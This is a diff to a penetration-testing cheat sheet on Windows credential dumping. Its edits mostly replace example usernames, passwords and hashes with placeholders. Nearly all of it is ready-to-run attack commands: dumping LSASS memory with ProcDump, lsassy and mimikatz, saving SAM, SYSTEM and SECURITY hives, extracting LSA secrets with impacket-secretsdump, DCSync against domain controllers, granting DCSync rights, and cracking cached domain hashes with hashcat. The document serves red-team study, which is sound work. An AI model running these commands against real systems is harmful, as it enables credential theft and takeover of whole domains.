@@ -24,16 +24,20 @@ Invoke-Mimikatz -DumpCreds
 
 ```text
 Task Manager → Details tab → Right-click lsass.exe → Create dump file
-# Saved to: C:\Users\<USER>\AppData\Local\Temp\lsass.DMP
+# Saved to: C:\Users\<USERNAME>\AppData\Local\Temp\lsass.DMP
 ```
 
 ### ProcDump (Windows)
 
-```cmd
-# Standard dump
-procdump.exe -accepteula -ma lsass.exe lsass.dmp
+Standard dump:
 
-# Clone method (PssCaptureSnapshot — avoids reading lsass directly)
+```cmd
+procdump.exe -accepteula -ma lsass.exe lsass.dmp
+```
+
+Clone method (PssCaptureSnapshot, avoids reading lsass directly):
+
+```cmd
 procdump.exe -accepteula -r -ma lsass.exe lsass.dmp
 ```
 
@@ -54,9 +58,9 @@ cd "C:\Program Files (x86)\Cisco Systems\Cisco Jabber\x64\"
 ### `lsassy` (Linux — Remote)
 
 ```bash
-lsassy -d corp.local -u john -p Password123 <TARGET_IP>
-lsassy -d corp.local -u john -H <NTLM_HASH> <TARGET_IP>
-nxc smb <TARGET_IP> -u john -p Password123 -M lsassy
+lsassy -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' <TARGET_IP>
+lsassy -d '<DOMAIN>' -u '<USERNAME>' -H '<NT_HASH>' <TARGET_IP>
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M lsassy
 ```
 
 ### `pypykatz` (Linux — Offline Parse)
@@ -81,7 +85,6 @@ reg save HKLM\SAM C:\temp\SAM
 reg save HKLM\SYSTEM C:\temp\SYSTEM
 reg save HKLM\SECURITY C:\temp\SECURITY
 
-# LOLBin alternative (VSS)
 esentutl.exe /y /vss C:\Windows\System32\config\SAM /d C:\temp\sam
 esentutl.exe /y /vss C:\Windows\System32\config\SYSTEM /d C:\temp\system
 ```
@@ -91,15 +94,15 @@ esentutl.exe /y /vss C:\Windows\System32\config\SYSTEM /d C:\temp\system
 ```bash
 impacket-secretsdump -sam SAM -system SYSTEM LOCAL
 samdump2 SYSTEM SAM
-pypykatz registry --sam SAM SYSTEM
+pypykatz registry --sam SAM --system SYSTEM
 ```
 
 ### Remote & Mimikatz
 
 ```bash
-nxc smb <TARGET_IP> -u john -p Password123 --sam
-nxc smb <TARGET_IP> -u john -H <NTLM_HASH> --sam
-impacket-secretsdump corp.local/john:Password123@<TARGET_IP>
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --sam
+nxc smb <TARGET_IP> -u '<USERNAME>' -H '<NT_HASH>' --sam
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
 ```
 
 ```cmd
@@ -117,17 +120,16 @@ LSA Secrets store service account passwords, cached credentials, DPAPI keys, aut
 ```cmd
 .\mimikatz.exe "privilege::debug" "token::elevate" "lsadump::secrets" "exit"
 
-# Offline from hives
 reg save HKLM\SYSTEM C:\temp\system
 reg save HKLM\SECURITY C:\temp\security
 .\mimikatz.exe "lsadump::secrets /system:C:\temp\system /security:C:\temp\security" "exit"
 ```
 
 ```bash
-impacket-secretsdump corp.local/john:Password123@<TARGET_IP>
-impacket-secretsdump -hashes :<NTLM_HASH> corp.local/john@<TARGET_IP>
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
+impacket-secretsdump -hashes ':<NT_HASH>' '<DOMAIN>/<USERNAME>@<TARGET_IP>'
 impacket-secretsdump -sam SAM -security SECURITY -system SYSTEM LOCAL
-nxc smb <TARGET_IP> -u john -p Password123 --lsa
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --lsa
 ```
 
 ---
@@ -141,25 +143,25 @@ nxc smb <TARGET_IP> -u john -p Password123 --lsa
 ### DCSync (Linux & Windows)
 
 ```bash
-impacket-secretsdump corp.local/administrator:Password123@<DC_IP> -just-dc
-impacket-secretsdump corp.local/administrator:Password123@<DC_IP> -just-dc-ntlm
-impacket-secretsdump corp.local/administrator:Password123@<DC_IP> -just-dc-user krbtgt
-nxc smb <DC_IP> -u administrator -p Password123 --ntds
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<DC_IP>' -just-dc
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<DC_IP>' -just-dc-ntlm
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<DC_IP>' -just-dc-user krbtgt
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --ntds
 ```
 
 ```cmd
-.\mimikatz.exe "lsadump::dcsync /domain:corp.local /all /csv" "exit"
-.\mimikatz.exe "lsadump::dcsync /domain:corp.local /user:krbtgt" "exit"
+.\mimikatz.exe "lsadump::dcsync /domain:<DOMAIN> /all /csv" "exit"
+.\mimikatz.exe "lsadump::dcsync /domain:<DOMAIN> /user:krbtgt" "exit"
 ```
 
 Add DCSync rights if you have `WriteDACL` on the domain:
 
 ```powershell
-Add-DomainObjectAcl -TargetIdentity "DC=corp,DC=local" -PrincipalIdentity john -Rights DCSync
+Add-DomainObjectAcl -TargetIdentity "DC=<DOMAIN>,DC=<TLD>" -PrincipalIdentity '<USERNAME>' -Rights DCSync
 ```
 
 ```bash
-bloodyAD --host <DC_IP> -d corp.local -u john -p Password123 add dcsync "john"
+bloodyAD --host <DC_IP> -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' add dcsync '<USERNAME>'
 ```
 
 ### `ntdsutil` (On DC)
@@ -208,12 +210,12 @@ Stored in `HKLM\SECURITY\Cache`. Cannot be used for Pass-the-Hash — must be cr
 ```
 
 ```bash
-impacket-secretsdump corp.local/admin:Password123@<TARGET_IP>
-nxc smb <TARGET_IP> -u admin -p Password123 --lsa
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --lsa
 ```
 
 Crack with Hashcat (mode `2100`, format `$DCC2$10240#username#hash`, slow/GPU recommended):
 
 ```bash
-hashcat -m 2100 '$DCC2$10240#john#3407de6ff2f044ab21711a394d85f3b8' rockyou.txt
+hashcat -m 2100 '<DCC2_HASH>' <WORDLIST>
 ```
